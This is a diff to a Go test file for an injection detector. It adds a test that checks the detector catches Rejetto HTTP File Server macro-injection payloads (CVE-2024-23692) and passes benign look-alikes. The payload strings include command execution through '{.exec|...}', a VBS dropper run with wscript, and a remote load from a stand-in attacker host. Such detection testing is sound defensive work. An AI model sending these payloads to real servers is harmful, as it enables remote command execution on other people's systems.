@@ -232,8 +232,11 @@ func FuzzLiteralsAreExhaustive(f *testing.F) {
 		if !d.Analyze([]byte(value)).Detected() {
 			return
 		}
+		// The prefilter folds ASCII case, so a literal covers a value that
+		// contains it in any ASCII case -- and no more than that.
+		folded := asciiLower(value)
 		for _, l := range lits {
-			if strings.Contains(value, l) {
+			if strings.Contains(folded, asciiLower(l)) {
 				return
 			}
 		}
@@ -307,5 +310,47 @@ func TestRealTemplatesAreNotProbes(t *testing.T) {
 					v, got.Score)
 			}
 		})
+	}
+}
+
+func asciiLower(s string) string {
+	b := []byte(s)
+	for i, c := range b {
+		if c >= 'A' && c <= 'Z' {
+			b[i] = c + ('a' - 'A')
+		}
+	}
+	return string(b)
+}
+
+// TestHFSMacroInjection covers Rejetto HTTP File Server's macro language, which
+// this detector did not read at all: the public exploit for CVE-2024-23692 sent
+// "%}{.exec|{.?cmd.}|timeout=15|out=abc.}" in the search parameter and scored
+// zero, because no delimiter it knew opens with "{.".
+func TestHFSMacroInjection(t *testing.T) {
+	d := New()
+	for _, attack := range []string{
+		"%xxx%url%:%password%}{.exec|{.?cmd.}|timeout=15|out=abc.}{.?n.}{.?n.}RESULT:{.?n.}{.^abc.}===={.?n.}",
+		"\x00{.exec|cmd.exe /c whoami.}",
+		"{.save|%TEMP%\\x.vbs|CreateObject.}{.exec|wscript.exe //B %TEMP%\\x.vbs.}",
+		"{.EXEC|calc.}",
+		"{.load|http://attacker.test/x.txt.}",
+		"{.append|c:\\x.bat|whoami.}",
+	} {
+		if v := d.Analyze([]byte(attack)); !v.Detected() {
+			t.Errorf("missed %q (score %d, signals %v)", attack, v.Score, v.Signals)
+		}
+	}
+	for _, benign := range []string{
+		"{.}",
+		"see the {.exec} section of the manual",
+		"menu {.?n.} placeholder",
+		"run exec|grep in the shell",
+		`{"cmd":"exec","args":[]}`,
+		"file {.save} dialog",
+	} {
+		if v := d.Analyze([]byte(benign)); v.Detected() {
+			t.Errorf("false positive on %q (score %d, signals %v)", benign, v.Score, v.Signals)
+		}
 	}
 }
